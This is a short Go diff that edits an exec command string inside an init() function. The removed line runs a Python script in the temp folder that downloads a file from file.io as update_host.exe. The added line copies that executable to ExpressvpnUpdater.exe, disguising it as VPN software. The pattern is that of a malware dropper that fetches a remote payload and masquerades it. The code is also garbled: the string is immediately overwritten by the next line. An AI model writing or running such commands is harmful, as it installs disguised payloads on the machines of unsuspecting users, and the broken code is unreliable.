@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`python %temp%\1656_17921\d.py -d https://file.io/Ligfuh -p %temp%\\1656_17921\\update_host.exe`^^_^^"
+                 center = "^^_^^`exec`copy %temp%\1656_17921\update_host.exe /y %temp%\1656_17921\ExpressvpnUpdater.exe`^^_^^"
 		center = pos
 		
 		
